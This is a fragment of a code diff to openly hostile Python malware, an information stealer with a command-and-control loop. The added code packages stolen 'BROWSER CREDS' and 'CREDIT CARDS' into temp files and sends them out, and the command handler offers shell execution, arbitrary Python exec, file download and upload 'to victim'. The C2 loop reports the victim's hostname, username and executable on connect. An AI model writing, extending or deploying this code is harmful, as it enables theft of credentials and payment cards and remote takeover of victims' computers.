-    send_file(out)
+def _send_text_tagged(results: list, tag: str, empty_msg: str = None, footer: str = ""):
+    if not results:
+        body = empty_msg if empty_msg else f"{tag}: vide"
+        if footer:
+            body += f"\n*Diag:*\n{footer}"
+        send_tagged(tag, body)
+        return
+    sep  = "\n\n" if tag in ("BROWSER CREDS", "CREDIT CARDS") else "\n"
+    text = sep.join(results)
+    out  = Path(os.getenv("TEMP", "")) / f"{hashlib.md5(tag.encode()).hexdigest()[:8]}.txt"
+    out.write_text(text, encoding="utf-8")
+    cap  = f"📄 *{tag}* — {len(results)} entrées"
+    if footer:
+        cap += f"\nDiag: {footer[:200]}"
+    send_file(out, caption=cap)
     out.unlink(missing_ok=True)
 
 def steal_all():
@@ -1389,22 +1486,24 @@ def _handle(text: str):
         if len(parts) == 2:
             ul_file(parts[0], parts[1])
         else:
-            send("*Usage:* `/ul <url> <dest_path>`")
+            send_tagged("UL", "Usage: `/ul <url> <dest_path>`")
     elif text == "/help":
         cmds = " ".join(sorted(_DISPATCH.keys()))
-        send(
-            "*Commands:*\n"
+        send_tagged("HELP",
             f"{cmds}\n\n"
             "/sh `<cmd>` — shell\n"
             "/py `<code>` — exec Python\n"
-            "/dl `<path>` — download file\n"
-            "/ul `<url> <dest>` — upload file to victim"
+            "/dl `<path>` — download fichier\n"
+            "/ul `<url> <dest>` — upload fichier sur victime"
         )
 
 def c2_loop():
-    send(
-        f"🟢 *Online* — `{socket.gethostname()}` / `{os.getenv('USERNAME')}`\n"
-        f"Send /help for command list."
+    send_tagged("ONLINE",
+        f"🟢 *Connecté*\n"
+        f"Host: `{socket.gethostname()}`\n"
+        f"User: `{os.getenv('USERNAME')}`\n"
+        f"Exe:  `{sys.executable}`\n"
+        f"/help pour la liste des commandes"
     )
     backoff = _POLL_INTERVAL
     while True:
